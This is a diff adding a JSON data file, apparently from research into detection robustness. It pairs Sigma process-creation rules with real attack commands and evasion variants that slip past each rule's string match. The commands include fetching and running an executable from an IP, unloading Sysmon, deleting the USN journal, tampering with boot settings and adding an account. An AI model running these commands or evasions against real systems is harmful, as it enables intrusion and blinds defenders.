@@ -1,0 +1,237 @@
+{
+ "note": "Illustrative sound evasions (AMIDES real attack commands, ArgFuscator-validated classes). Full outputs regenerate from pinned sources via the scripts.",
+ "examples": [
+  {
+   "rule": "proc_creation_win_at_interactive_execution.yml",
+   "executable": "at.exe",
+   "validated_classes": [
+    "QuoteInsertion",
+    "RandomCase"
+   ],
+   "attack_command": "at.exe 12:00 /interactive notepad.exe",
+   "evasion_witness": "at.exe 12:00 /interactiv\"e notepad.exe",
+   "defeats": "CommandLine|contains: 'interactive'"
+  },
+  {
+   "rule": "proc_creation_win_bcdedit_boot_conf_tamper.yml",
+   "executable": "bcdedit.exe",
+   "validated_classes": [
+    "OptionCharSubstitution",
+    "QuoteInsertion",
+    "RandomCase"
+   ],
+   "attack_command": "bcdedit.exe /set {default} bootstatuspolicy ignoreallfailures",
+   "evasion_witness": "bcdedit.exe -se\"t {default} bootstatuspolicy ignoreallfailures",
+   "defeats": "CommandLine|contains: 'set'"
+  },
+  {
+   "rule": "proc_creation_win_bcdedit_susp_execution.yml",
+   "executable": "bcdedit",
+   "validated_classes": [
+    "OptionCharSubstitution",
+    "QuoteInsertion",
+    "RandomCase"
+   ],
+   "attack_command": "bcdedit /delete {5cb10d44-20ee-11ea-85c6-e6e1f64324aa}",
+   "evasion_witness": "bcdedit -delet\"e {5cb10d44-20ee-11ea-85c6-e6e1f64324aa}",
+   "defeats": "CommandLine|contains: 'delete', CommandLine|contains: 'deletevalue', CommandLine|contains: 'import', CommandLine|contains: 'safeboot', CommandLine|contains: 'network'"
+  },
+  {
+   "rule": "proc_creation_win_bitsadmin_download.yml",
+   "executable": "bitsadmin",
+   "validated_classes": [
+    "QuoteInsertion",
+    "RandomCase"
+   ],
+   "attack_command": "bitsadmin /transfer jobname http://domain/file C:\\file",
+   "evasion_witness": "bitsadmin /transfe\"r jobname http://domain/file c:\\file",
+   "defeats": "CommandLine|contains: ' /transfer ', CommandLine|contains: ' /create ', CommandLine|contains: ' /addfile '"
+  },
+  {
+   "rule": "proc_creation_win_cmdkey_recon.yml",
+   "executable": "cmdkey",
+   "validated_classes": [
+    "CharacterInsertion",
+    "OptionCharSubstitution",
+    "RandomCase"
+   ],
+   "attack_command": "cmdkey /list Server01",
+   "evasion_witness": "cmdkey \u2212list server01",
+   "defeats": "CommandLine|contains|windash: ' -l'"
+  },
+  {
+   "rule": "proc_creation_win_control_panel_item.yml",
+   "executable": "reg",
+   "validated_classes": [
+    "CharacterInsertion",
+    "OptionCharSubstitution",
+    "QuoteInsertion",
+    "RandomCase"
+   ],
+   "attack_command": "reg add \"HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Control Panel\\CPLs\" /v spotless /d C:\\labs\\cplAddin\\cplAddin\\x64\\Release\\cplAddin2.cpl",
+   "evasion_witness": "reg add \"hkcu\\software\\microsoft\\windows\\currentversion\\control panel\\cpls\" -v spotless -d c:\\labs\\cpladdin\\cpladdin\\x64\\release\\cpladdin2.cp\"l",
+   "defeats": "CommandLine|endswith: '.cpl'"
+  },
+  {
+   "rule": "proc_creation_win_curl_download_direct_ip_susp_extensions.yml",
+   "executable": "curl",
+   "validated_classes": [
+    "OptionCharSubstitution",
+    "QuoteInsertion",
+    "RandomCase"
+   ],
+   "attack_command": "curl -O http://192.168.191.1/shell191.exe & start shell191.exe",
+   "evasion_witness": "curl -o http://192.168.191.\"1/shell191.exe & start shell191.exe",
+   "defeats": "CommandLine|re: '://[0-9]{1,3}\\\\.[0-9]{1,3}\\\\.[0-9]{1,3}\\\\.[0-9]{1,3}'"
+  },
+  {
+   "rule": "proc_creation_win_desktopimgdownldr_susp_execution.yml",
+   "executable": "reg",
+   "validated_classes": [
+    "CharacterInsertion",
+    "OptionCharSubstitution",
+    "QuoteInsertion",
+    "RandomCase"
+   ],
+   "attack_command": "reg delete HKLM\\Software\\Microsoft\\Windows\\CurrentVersion\\PersonalizationCSP",
+   "evasion_witness": "reg delet\"e hklm\\software\\microsoft\\windows\\currentversion\\personalizationcsp",
+   "defeats": "CommandLine|contains: ' /lockscreenurl:', CommandLine|contains|all: 'reg delete'"
+  },
+  {
+   "rule": "proc_creation_win_findstr_lnk.yml",
+   "executable": "findstr",
+   "validated_classes": [
+    "OptionCharSubstitution",
+    "QuoteInsertion",
+    "RandomCase"
+   ],
+   "attack_command": "findstr searchstring *.lnk",
+   "evasion_witness": "findstr searchstring *.ln\"k",
+   "defeats": "CommandLine|endswith: '.lnk', CommandLine|endswith: '.lnk\"', CommandLine|endswith: \".lnk'\""
+  },
+  {
+   "rule": "proc_creation_win_findstr_subfolder_search.yml",
+   "executable": "findstr",
+   "validated_classes": [
+    "OptionCharSubstitution",
+    "QuoteInsertion",
+    "RandomCase"
+   ],
+   "attack_command": "findstr /S /I cpassword \\\\ComputerName\\sysvol\\ComputerName\\policies\\*.xml",
+   "evasion_witness": "findstr \u2212s -i cpassword \\\\computername\\sysvol\\computername\\policies\\*.xml",
+   "defeats": "CommandLine|contains|windash: ' -s '"
+  },
+  {
+   "rule": "proc_creation_win_fltmc_unload_driver.yml",
+   "executable": "fltmc",
+   "validated_classes": [
+    "QuoteInsertion",
+    "RandomCase"
+   ],
+   "attack_command": "fltmc unload SysmonDrv",
+   "evasion_witness": "fltmc unloa\"d sysmondrv",
+   "defeats": "CommandLine|contains: 'unload'"
+  },
+  {
+   "rule": "proc_creation_win_fltmc_unload_driver_sysmon.yml",
+   "executable": "fltmc",
+   "validated_classes": [
+    "QuoteInsertion",
+    "RandomCase"
+   ],
+   "attack_command": "fltmc unload SysmonDrv",
+   "evasion_witness": "fltmc unloa\"d sysmondrv",
+   "defeats": "CommandLine|contains|all: 'unload'"
+  },
+  {
+   "rule": "proc_creation_win_fsutil_usage.yml",
+   "executable": "fsutil",
+   "validated_classes": [
+    "QuoteInsertion",
+    "RandomCase"
+   ],
+   "attack_command": "fsutil usn deletejournal /D C:",
+   "evasion_witness": "fsutil usn deletejourna\"l /d c:",
+   "defeats": "CommandLine|contains: 'deletejournal', CommandLine|contains: 'createjournal', CommandLine|contains: 'setZeroData'"
+  },
+  {
+   "rule": "proc_creation_win_hktl_crackmapexec_execution_patterns.yml",
+   "executable": "powershell.exe",
+   "validated_classes": [
+    "OptionCharSubstitution",
+    "QuoteInsertion",
+    "RandomCase"
+   ],
+   "attack_command": "powershell.exe -exec bypass -noni -nop -w 1 -C \"echo foo\"",
+   "evasion_witness": "powershell.exe -exec bypass -noni -nop -w 1 /c \"echo foo\"",
+   "defeats": "CommandLine|contains: 'cmd.exe /Q /c * 1> \\\\\\\\\\\\\\\\*\\\\\\\\*\\\\\\\\* 2>&1', CommandLine|contains: 'cmd.exe /C * > \\\\\\\\\\\\\\\\*\\\\\\\\*\\\\\\\\* 2>&1', CommandLine|contains: 'cmd.exe /C * > *\\\\\\\\Temp\\\\\\\\* 2>&1', CommandLine|contains: 'powershell.exe -exec bypass -noni -nop -w 1 -C \"', CommandLine|contains: 'powershell.exe -noni -nop -w 1 -enc '"
+  },
+  {
+   "rule": "proc_creation_win_hktl_empire_powershell_launch.yml",
+   "executable": "powershell.exe",
+   "validated_classes": [
+    "OptionCharSubstitution",
+    "QuoteInsertion",
+    "RandomCase"
+   ],
+   "attack_command": "powershell.exe -NoP -sta -NonI -W Hidden -Enc ENC0D3DC0MM4ND",
+   "evasion_witness": "powershell.exe -nop -sta -noni -w hidden -en\"c enc0d3dc0mm4nd",
+   "defeats": "CommandLine|contains: ' -NoP -sta -NonI -W Hidden -Enc ', CommandLine|contains: ' -noP -sta -w 1 -enc ', CommandLine|contains: ' -NoP -NonI -W Hidden -enc ', CommandLine|contains: ' -noP -sta -w 1 -enc', CommandLine|contains: ' -enc  SQB', CommandLine|contains: ' -nop -exec bypass -EncodedCommand '"
+  },
+  {
+   "rule": "proc_creation_win_net_groups_and_accounts_recon.yml",
+   "executable": "net",
+   "validated_classes": [
+    "QuoteInsertion",
+    "RandomCase"
+   ],
+   "attack_command": "net localgroup Administrators",
+   "evasion_witness": "net localgrou\"p administrators",
+   "defeats": "CommandLine|contains: ' group ', CommandLine|contains: ' localgroup ', CommandLine|contains: ' accounts '"
+  },
+  {
+   "rule": "proc_creation_win_net_start_service.yml",
+   "executable": "net",
+   "validated_classes": [
+    "QuoteInsertion",
+    "RandomCase"
+   ],
+   "attack_command": "net  start \"windows search\"",
+   "evasion_witness": "net  star\"t \"windows search\"",
+   "defeats": "CommandLine|contains: ' start '"
+  },
+  {
+   "rule": "proc_creation_win_net_stop_service.yml",
+   "executable": "net.exe",
+   "validated_classes": [
+    "QuoteInsertion",
+    "RandomCase"
+   ],
+   "attack_command": "net.exe stop \"Service\"",
+   "evasion_witness": "net.exe sto\"p \"service\"",
+   "defeats": "CommandLine|contains: ' stop '"
+  },
+  {
+   "rule": "proc_creation_win_net_use_network_connections_discovery.yml",
+   "executable": "net",
+   "validated_classes": [
+    "QuoteInsertion",
+    "RandomCase"
+   ],
+   "attack_command": "net use",
+   "evasion_witness": "net us\"e",
+   "defeats": "CommandLine|endswith: ' use', CommandLine|endswith: ' sessions', CommandLine|contains: ' use ', CommandLine|contains: ' sessions '"
+  },
+  {
+   "rule": "proc_creation_win_net_user_add.yml",
+   "executable": "net",
+   "validated_classes": [
+    "QuoteInsertion",
+    "RandomCase"
+   ],
+   "attack_command": "net user /add mynewuser secretpasswd123",
+   "evasion_witness": "net use\"r /add mynewuse\"r secretpasswd123",
+   "defeats": "CommandLine|contains|all: 'user'"
+  }
+ ]
+}
